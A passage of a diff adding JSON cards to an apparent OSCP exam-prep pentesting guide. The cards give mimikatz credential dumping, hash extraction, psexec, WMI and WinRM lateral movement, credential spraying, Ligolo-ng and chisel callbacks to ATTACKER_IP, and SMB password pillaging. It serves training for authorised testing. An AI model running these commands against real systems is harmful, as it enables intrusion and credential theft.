they are the ones that get blocked. Capture evidence as you go - the whoami output, the host's IP configuration and the dumped material together, on the host they came from - because reconstructing which hash came from which box at hour eight does not work. Then take every credential back through the new-credential loop.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hashes, stored credentials or a plaintext recovered - spray each, mark owned, re-query the path to Domain Admins"
+   },
+   {
+    "set": "done_none",
+    "when": "Dump ran, Credential Manager empty, nothing reusable - a real result; this host's value is its network position, not its secrets"
+   },
+   {
+    "set": "review",
+    "when": "Dump partial, or mimikatz was blocked and you have not yet tried the remote dump or the saved-hive route"
+   },
+   {
+    "set": "blocked",
+    "when": "Access denied - you are not admin or not elevated on this host. Escalate before returning to this card"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-psexec ./user:'password'@$IP",
+    "explanation": "SYSTEM shell with the local credential - this is how you get the elevated context the mimikatz commands need"
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
+    "explanation": "[WIN · mimikatz] In-memory credentials: NT hashes, Credential Manager plaintext and wdigest where it is enabled",
+    "note": "Needs SeDebugPrivilege, which a local admin has from an elevated prompt. Reads LSASS, so this is the command AV blocks most often."
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"exit\"",
+    "explanation": "[WIN · mimikatz] Local SAM hashes read directly from the hive",
+    "note": "Needs SYSTEM, because the SAM hive is locked by the OS. Get SYSTEM first, or use the remote dump and hive routes instead."
+   },
+   {
+    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak",
+    "explanation": "[WIN] Save the hives on the target and extract them on Kali - the offline route when mimikatz cannot run",
+    "note": "Needs an elevated shell. These two hives give you the SAM; add the SECURITY hive if you also want LSA secrets."
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u 'user' -p 'password'",
+    "explanation": "WinRM shell in the user's own context, for browsing files and running PowerShell"
+   },
+   {
+    "cmd": "xfreerdp /v:$IP /u:user /p:'password' /cert-ignore /clipboard",
+    "explanation": "RDP for a desktop session, when you need to see the host rather than script it"
+   }
+  ],
+  "install": "mimikatz is not installed on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when the mimikatz package is installed.",
+  "seeAlso": [
+   {
+    "id": "v3-sa-postwin-standalone",
+    "title": "Windows post-exploit — dump local creds & check for AD",
+    "why": "the standalone version, without the domain checks"
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-7",
+  "phase": "AD Set: Lateral Movement",
+  "title": "PsExec / WMI / WinRM",
+  "description": "With credentials or hashes, move to other domain machines. PsExec = SYSTEM shell, WMI = stealthier, WinRM = cleanest. Try all three.",
+  "commands": [
+   {
+    "cmd": "nxc smb $SUBNET -u user -p 'password' -d domain.local",
+    "explanation": "Spray the credential across the subnet first, so you execute against a host where it actually works. (Pwn3d!) marks local admin"
+   },
+   {
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "explanation": "PsExec where the account is local admin: it writes a service binary to ADMIN$ and gives you a SYSTEM shell"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "evil-winrm",
+    "url": "https://github.com/Hackplayers/evil-winrm"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: AD & Pivoting",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-active-directory-and-pivoting-cheat-sheet-af42c46fd67b"
+   },
+   {
+    "label": "Lateral Movement: Pass the Hash",
+    "url": "https://www.hackingarticles.in/lateral-movement-pass-the-hash-attack/"
+   },
+   {
+    "label": "Lateral Movement: Pass the Ticket",
+    "url": "https://www.hackingarticles.in/lateral-movement-pass-the-ticket-attack/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn a credential that works somewhere into an interactive shell on the right host, at the highest access level that credential allows.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A validated credential or NT hash",
+    "need": "cred"
+   },
+   {
+    "text": "More than one host, so the spray has somewhere to look",
+    "need": "hosts"
+   },
+   {
+    "text": "Edit the 10.10.10.0/24 in the spray command to your actual scope"
+   }
+  ],
+  "expected": "The spray prints a line per host with a plus marker, (Pwn3d!) or STATUS_LOGON_FAILURE. psexec prints its upload and service-creation steps and then a C:\\Windows\\system32> prompt where whoami returns nt authority\\system. evil-winrm drops you at a PS prompt in the user's own profile directory.",
+  "interpretation": "The methods are not interchangeable, and the difference is the access level you end up with. psexec and smbexec give SYSTEM; wmiexec, atexec and evil-winrm give the user's own context, which matters the moment you want to read another user's files or dump the SAM. All of psexec, wmiexec, smbexec and atexec need local admin on the target, because they write to ADMIN$ or IPC$ and create a service or a task - a valid non-admin credential will authenticate and then fail at execution, and that is a rights answer rather than a broken tool. evil-winrm is the exception that can work without admin. Work in roughly increasing order of noise - evil-winrm, then wmiexec, then smbexec, then psexec - because psexec's dropped binary is the most heavily signatured thing on this card. A credential that fails on every host right after you cracked it is usually a format problem: the wrong domain prefix, or a local account being presented as a domain one. Spray before you execute, and then stop at one working shell; running all seven methods against the same host is the time sink this card exists to prevent.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Shell on a host - record whether it is SYSTEM or the user's context, then dump credentials from it"
+   },
+   {
+    "set": "done_none",
+    "when": "Credential sprayed across the scope: admin nowhere and WinRM nowhere - COMPLETE for execution; it is still useful for domain reads and roasting"
+   },
+   {
+    "set": "review",
+    "when": "Authenticates but every execution method fails - AV or rights. Try a host that reported (Pwn3d!), or another method"
+   },
+   {
+    "set": "blocked",
+    "when": "No host in scope answers on 445 or 5985 - fix routing or the pivot before trying more methods"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "evil-winrm -i $IP -u user -p 'password'",
+    "explanation": "PowerShell shell over WinRM on 5985, in the user's own context",
+    "note": "The one method that can work for a non-admin, if the account is in Remote Management Users. Usually the quietest option, so try it first."
+   },
+   {
+    "cmd": "impacket-wmiexec domain.local/user:password@$IP",
+    "explanation": "Semi-interactive shell through WMI, in the user's own context rather than SYSTEM",
+    "note": "Each command runs as a separate process, so there is no persistent working directory or environment."
+   },
+   {
+    "cmd": "impacket-smbexec domain.local/user:password@$IP",
+    "explanation": "Shell through a temporary service rather than an uploaded binary",
+    "note": "The one to try when psexec's dropped binary gets caught by AV."
+   },
+   {
+    "cmd": "impacket-atexec domain.local/user:password@$IP 'whoami'",
+    "explanation": "Run a single command via a scheduled task, when you want output rather than a session"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local --reuse",
+    "explanation": "nxc_plus sprays a looted credential across every host to find where it is reused",
+    "note": "Needs nxc_plus installed, and it reaches hosts other than the one in -t. Keep it inside your scope."
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -H 'aad3b435:NTHASH'",
+    "explanation": "nxc_plus pass-the-hash across every protocol at once",
+    "note": "Needs nxc_plus installed. The aad3b435 field is the LM half; only the NT half matters."
+   }
+  ],
+  "install": "nxc_plus (two alternatives) is not a stock Kali package - see its own card. Impacket, NetExec and evil-winrm are all stock."
+ },
+ {
+  "id": "v3-ad-8",
+  "phase": "AD Set: Lateral Movement",
+  "title": "Pivoting with Ligolo-ng",
+  "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (one with 2+ NICs). First find one — not every box is dual-homed. Run ipconfig/route print to check BEFORE deploying the agent. If the box has only 1 NIC on your subnet, skip it and look for another pivot host.",
+  "commands": [
+   {
+    "cmd": "clip ipconfig /all",
+    "explanation": "[CLIP->WIN] First question, before anything else: does this host have a second NIC at all? One adapter on your own subnet means it cannot pivot"
+   },
+   {
+    "cmd": "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+    "explanation": "[KALI] Start the proxy with a self-signed certificate and wait for the agent to call back on 11601"
+   },
+   {
+    "cmd": "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "explanation": "[CLIP->WIN] Run the agent on the target so it connects out to you. -ignore-cert is required because the proxy certificate is self-signed"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "How to do Pivoting and Tunneling",
+    "url": "https://medium.com/@zoroya007/how-to-do-pivoting-and-tunneling-09111b2fac2c"
+   },
+   {
+    "label": "Tunnel & Pivot with Ligolo-ng",
+    "url": "https://software-sinner.medium.com/how-to-tunnel-and-pivot-networks-using-ligolo-ng-cf828e59e740"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether your foothold host can route you into a second subnet, and if so get Kali sending traffic through it.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell or RDP session on the candidate pivot host",
+    "need": "shell"
+   },
+   {
+    "text": "The ligolo tun interface created once per Kali boot - that is the ip tuntap command in the alternatives"
+   },
+   {
+    "text": "The agent binary on the target, by RDP drive share or over HTTP, matching the target's architecture"
+   }
+  ],
+  "expected": "ipconfig /all showing two adapters with addresses on different subnets is the green light. The proxy prints a banner and then an agent-joined line naming the host and user. ifconfig inside the proxy lists the agent's own interfaces. After the tunnel is up and the route added, ip route on Kali shows the internal range pointed at dev ligolo, and a scan through it returns real results.",
+  "interpretation": "The full order is: create the tun interface once, start the proxy, get the agent running on the target, then inside the proxy select the session, read ifconfig, bring the tunnel up, and only then add the route on Kali. Skipping the session and tunnel-up steps is the usual reason the route exists and nothing on the far side answers. Read the subnet off the agent's own ifconfig - the 172.16.0.0/24 in the route command is an example, and routing a range you guessed will blackhole your own traffic instead. The clip-prefixed commands do not run on Kali: they put a Windows command on your clipboard for right-click paste into an RDP window. Check for the second NIC before deploying anything, because an agent on a single-homed host connects perfectly and gives you nothing. One version note: older builds bring the tunnel up with start, and newer builds renamed that command, so if start is not recognised list the available commands in the proxy rather than concluding the tunnel failed. The payoff, once routed, is that every tool works normally against real internal IPs with no proxychains - which is the reason to prefer this over a SOCKS proxy whenever you can get it. The remaining Ligolo-ng commands — teardown, the alternative transports and the troubleshooting steps — are not repeated here; they are on the pivoting reference card, which is the complete treatment.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Route is up and internal hosts answer through it - start scanning the new subnet"
+   },
+   {
+    "set": "done_none",
+    "when": "Checked and this host has a single NIC on your own subnet - it cannot pivot, COMPLETE; look for another candidate"
+   },
+   {
+    "set": "review",
+    "when": "Agent connected but nothing routes - confirm the session was selected, the tunnel was started, and the subnet in the route matches the agent's ifconfig"
+   },
+   {
+    "set": "blocked",
+    "when": "Agent will not call back, or will not run - outbound to 11601 is filtered or the binary is wrong for the architecture. Try the SOCKS alternatives"
+   }
+  ],
+  "alternatives": [],
+  "conditional": {
+   "when": "you need to reach a subnet you cannot route to, and you hold access on a host that may sit on both"
+  },
+  "install": "ligolo-ng may not be present on a stock install - check with `which ligolo-proxy`, and have both the proxy and an agent binary for the target's architecture ready before exam day rather than during it.",
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "the full Ligolo-ng reference, including teardown and troubleshooting"
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-9",
+  "phase": "AD Set: Lateral Movement",
+  "title": "Chisel & SSH tunneling (alternatives)",
+  "description": "If Ligolo isn't available, use chisel or SSH tunnels.",
+  "commands": [
+   {
+    "cmd": "chisel server -p 8000 --reverse",
+    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round"
+   },
+   {
+    "cmd": "./chisel client ATTACKER_IP:8000 R:socks",
+    "explanation": "Chisel client on the target, opening a reverse SOCKS proxy back through that connection"
+   },
+   {
+    "cmd": "proxychains4 nxc smb 172.16.0.10",
+    "explanation": "Run your tools through the proxy. Note which local port chisel actually opened before trusting proxychains"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "sshuttle",
+    "url": "https://github.com/sshuttle/sshuttle"
+   },
+   {
+    "label": "proxychains-ng",
+    "url": "https://github.com/rofl0r/proxychains-ng"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Pivoting OSCP: Chisel & Proxychains",
+    "url": "https://yevhsec1.medium.com/pivoting-oscp-chisel-proxychains-d901dd50d40"
+   },
+   {
+    "label": "Chisel: Pivoting into Subnetworks",
+    "url": "https://medium.com/@tamarisk/chisel-pivoting-techniques-moving-into-subnetworks-aee02e4598cd"
+   },
+   {
+    "label": "A Detailed Guide on Chisel",
+    "url": "https://www.hackingarticles.in/a-detailed-guide-on-chisel/"
+   },
+   {
+    "label": "Comprehensive Guide on SSH Tunneling",
+    "url": "https://www.hackingarticles.in/comprehensive-guide-on-ssh-tunneling/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get traffic into an internal subnet with a SOCKS proxy or a port forward, when a routed tunnel is not available.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Access on a host that reaches both networks",
+    "need": "shell"
+   },
+   {
+    "text": "A chisel binary for the target's OS and architecture, transferred to it - or SSH credentials, for the ssh variants",
+    "need": "cred"
+   }
+  ],
+  "expected": "The chisel server prints a listening line and then a session-opened line when the client connects, including the local port it opened for the SOCKS proxy. proxychains4 prefixes every connection with a bracketed proxy-chains line showing OK or denied per socket, so you can see whether traffic is going through the proxy at all.",
+  "interpretation": "One mismatch accounts for most of the lost time here: chisel's reverse SOCKS listener comes up on 127.0.0.1:1080 by default, while the shipped /etc/proxychains4.conf points at 127.0.0.1:9050 for Tor. Read the port chisel prints and edit the config, or every connection will be refused with a perfectly working tunnel. A SOCKS proxy carries TCP only - no ICMP and no raw packets - so ping will never work through it and nmap must be run as -sT -Pn or it reports nonsense that looks like a result. Anything that opens raw sockets or resolves names itself behaves oddly through proxychains, so prefer IP addresses over hostnames. Choose the shape to match the need: a dynamic proxy for broad enumeration, a local forward when you want exactly one service and no proxychains at all, and sshuttle when you want something that behaves like routing. Everything through a proxy is slow, so scan short port lists rather than full ranges, and expect timeouts to be the dominant cost. If the tunnel is up and a targeted scan through it finds no additional hosts, that is a genuine result about the second subnet rather than a tunnel fault.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Internal hosts reachable through the tunnel - record the proxy port and work the new subnet"
+   },
+   {
+    "set": "done_none",
+    "when": "Tunnel up and a scan through it shows nothing additional - the second network is empty or heavily filtered, record it"
+   },
+   {
+    "set": "review",
+    "when": "Tunnel up but proxychains reports denied on everything - check the SOCKS port against the config before changing anything else"
+   },
+   {
+    "set": "blocked",
+    "when": "Cannot transfer or run chisel and have no SSH credential on the pivot - find another pivot or another route"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ssh -D 9050 user@$IP",
+    "explanation": "Dynamic SOCKS proxy over SSH - the zero-install version when you already have SSH credentials on the pivot",
+    "note": "Listens on 127.0.0.1:9050, which happens to match the proxychains default."
+   },
+   {
+    "cmd": "ssh -L 445:172.16.0.10:445 user@$IP",
+    "explanation": "Forward a single internal service to a local port, no proxychains needed",
+    "note": "The cleanest option when you want exactly one service on one internal host."
+   },
+   {
+    "cmd": "sshuttle -r user@$IP $SUBNET",
+    "explanation": "Transparent routing over SSH, closest thing here to a real routed tunnel",
+    "note": "Needs Python on the pivot host and SSH credentials. No proxychains, so tools behave normally."
+   },
+   {
+    "cmd": "plink.exe -ssh -l kali -pw kali -R 9999:127.0.0.1:9999 ATTACKER_IP",
+    "explanation": "[WIN] Reverse port forward from a legacy Windows host with no OpenSSH",
+    "note": "Needs an SSH server running on your Kali. The password is on the command line and visible in process listings on the target."
+   },
+   {
+    "cmd": "plink.exe -ssh -D 1080 -l kali -pw kali ATTACKER_IP",
+    "explanation": "[WIN] SOCKS proxy from a Windows host with no SSH client",
+    "note": "Needs an SSH server on your Kali. plink.exe ships with Kali's windows-resources binaries."
+   }
+  ],
+  "conditional": {
+   "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
+  },
+  "install": "The chisel package is in Kali, but you also need a chisel binary built for the target's OS and architecture - collect both before exam day. sshuttle may need installing separately."
+ },
+ {
+  "id": "v3-ad-9a",
+  "phase": "AD Set: Lateral Movement",
+  "title": "RDP for lateral movement",
+  "description": "Sometimes you need a GUI session for running local tools, browsing files, or exploiting a GUI-only application.",
+  "commands": [
+   {
+    "cmd": "xfreerdp /v:$IP /u:domain.local\\\\admin /p:password /clipboard /cert-ignore /dynamic-resolution",
+    "explanation": "RDP with a domain credential. /clipboard is what makes the clip workflow possible, so do not drop it"
+   },
+   {
+    "cmd": "clip whoami /all",
+    "explanation": "[CLIP->WIN] Puts a Windows command on your Kali clipboard for right-click paste into the RDP session"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "kind": "check",
+  "objective": "Get an interactive desktop on a host where you hold a credential, for the cases where a command shell is not enough.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A credential or hash for an account on the host",
+    "need": "cred"
+   },
+   {
+    "text": "3389 open, and the account in Remote Desktop Users or the local Administrators group",
+    "need": "target"
+   }
+  ],
+  "expected": "xfreerdp prints certificate warnings and then a desktop window opens. A wrong password gives an explicit authentication error. A valid credential for an account that is not permitted RDP gives a logon-type refusal instead, which is a different message and a different problem.",
+  "interpretation": "Keep the two refusals apart: a wrong password and a valid password for an account that is not in Remote Desktop Users produce different errors, and reading the second as the first sends you back to crack a password that was already correct. The doubled backslash in the domain and user argument is shell escaping, not part of the username. Pass-the-hash over RDP is the awkward option: it needs Restricted Admin enabled, which is off by default and which you can only turn on with admin access you would already be using, and inside a Restricted Admin session outbound network access authenticates as the computer account rather than as you - so things you expect to work from that desktop may not. RDP through a tunnel is slow enough to be genuinely unpleasant, so prefer a shell unless the task really needs pixels. The drive share is the quiet reason to use RDP at all: it is a clean way to move a binary onto a host without a web server or an SMB write.",
+  "decision": [
+   {
+    "set": "done",
+    "when": "Desktop session open - do the GUI-only work, then go back to a shell for everything else"
+   },
+   {
+    "set": "review",
+    "when": "Credential valid but the logon is refused - the account is not permitted RDP; use a shell method instead of re-cracking anything"
+   },
+   {
+    "set": "blocked",
+    "when": "3389 closed or filtered, or the connection is refused outright - RDP is not available on this host"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "xfreerdp /v:$IP /u:admin /pth:<NTLM_HASH> /clipboard /cert-ignore",
+    "explanation": "RDP with a hash instead of a password",
+    "note": "Requires Restricted Admin mode on the target, which is off by default - so this usually needs the registry change below first."
+   },
+   {
+    "cmd": "reg add HKLM\\System\\CurrentControlSet\\Control\\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f",
+    "explanation": "[WIN] Enable Restricted Admin on the target so hash-based RDP works",
+    "note": "Runs on the target and needs an admin shell there already. Setting DisableRestrictedAdmin to 0 enables Restricted Admin: this changes the target's configuration, so note that you did it."
+   },
+   {
+    "cmd": "xfreerdp /v:172.16.0.10 /u:domain.local\\\\admin /p:password /clipboard /cert-ignore /proxy:socks5://127.0.0.1:1080",
+    "explanation": "RDP to an internal host through a SOCKS proxy",
+    "note": "The address and the proxy port are examples - substitute the internal host and the port your tunnel actually opened."
+   }
+  ],
+  "conditional": {
+   "when": "you need a GUI - a GUI-only application, file browsing by eye, or a drive share to move files in and out"
+  }
+ },
+ {
+  "id": "v3-ad-9b",
+  "phase": "AD Set: Lateral Movement",
+  "title": "SMB share pillaging",
+  "description": "Domain file shares often contain scripts with hardcoded credentials, config files, backup files, and sensitive documents. Always check SYSVOL and NETLOGON.",
+  "commands": [
+   {
+    "cmd": "smbclient //$DC_IP/SYSVOL -U 'user%password' -c 'recurse;prompt;mget *'",
+    "explanation": "Pull all of SYSVOL: GPO files, startup scripts and policy XML"
+   },
+   {
+    "cmd": "smbclient //$DC_IP/NETLOGON -U 'user%password' -c 'recurse;prompt;mget *'",
+    "explanation": "Pull NETLOGON: logon scripts, which are where mapped-drive passwords live"
+   },
+   {
+    "cmd": "find . -name '*.ps1' -o -name '*.bat' -o -name '*.vbs' -o -name '*.xml' | xargs grep -li 'password' 2>/dev/null",
+    "explanation": "Search what you downloaded. This reads local files, so it means nothing until the downloads have finished"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "smbmap",
+    "url": "https://github.com/ShawnDEvans/smbmap"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "title": "SYSVOL & NETLOGON are DC-only shares",
+    "text": "SYSVOL and NETLOGON exist ONLY on Domain Controllers — they're the replicated GPO/script shares. A member server or workstation has neither, so //<member>/SYSVOL returns NT_STATUS_BAD_NETWORK_NAME. Always point these at the DC ($DC_IP). For normal file shares (C$, custom shares) use the host you're actually pillaging ($IP)."
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether the domain's file shares hold credentials someone left behind in a script, a config or a backup.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "Any validated domain credential - these shares are readable by ordinary authenticated users",
+    "need": "cred"
+   },
+   {
+    "text": "SYSVOL and NETLOGON exist only on Domain Controllers, so these two commands go at $DC_IP",
+    "need": "dc"
+   },
+   {
+    "text": "Run the recursive downloads from an empty working directory"
+   }
+  ],
+  "expected": "smbclient prints each directory as it recurses and a getting-file line per file, leaving a tree in your current directory. NT_STATUS_BAD_NETWORK_NAME means you pointed it at a host that is not a Domain Controller. The grep prints matching filenames one per line, or nothing at all.",
+  "interpretation": "SYSVOL and NETLOGON are the right place to start because they are DC-only, replicated, and readable by every authenticated domain user - the access you already have is enough. The classic find is a Groups.xml under SYSVOL carrying a cpassword attribute: that value is encrypted with a key Microsoft published, so it is reversible rather than crackable, and Kali ships gpp-decrypt for exactly this. The other common hit is a logon script - .bat, .vbs or .ps1 - with a service or mapped-drive password written into it in clear. Two process points matter more than they sound. Download into an empty directory, because these commands drop a tree wherever you are standing and untangling it from your scans at hour six is miserable. And remember the search command reads local files, so running it before the download completes returns nothing and proves nothing. An empty result after a full download and search is a real finding: plenty of domains have a clean SYSVOL. For ordinary host shares use $IP, not $DC_IP - pointing a SYSVOL command at a member server is the mistake the note below exists to prevent. Finally, the user%password form is the -U argument, and a password containing % or ! needs careful quoting in zsh.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credential, a cpassword value or a script with a password in it - decrypt or extract, then run it through the new-credential loop"
+   },
+   {
+    "set": "done_none",
+    "when": "SYSVOL and NETLOGON downloaded in full and searched, nothing credential-shaped - COMPLETE for the DC shares; host shares are a separate pass"
+   },
+   {
+    "set": "review",
+    "when": "Download incomplete, or access denied partway through the tree - you have searched less than you think"
+   },
+   {
+    "set": "blocked",
+    "when": "BAD_NETWORK_NAME everywhere, or the credential is rejected - check you are pointing at the DC and that the credential still works"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $DC_IP -u user -p password --spider SYSVOL --pattern 'password|passwd|cred|secret'",
+    "explanation": "Search SYSVOL server-side for files whose contents match the pattern, without downloading the whole share"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p password -M spider_plus",
+    "explanation": "Comprehensive spidering with download through the spider_plus module",
+    "note": "Downloads as it walks and can pull a lot of data. Point it at a host's shares rather than at SYSVOL."
+   }
+  ]
+ }
+]
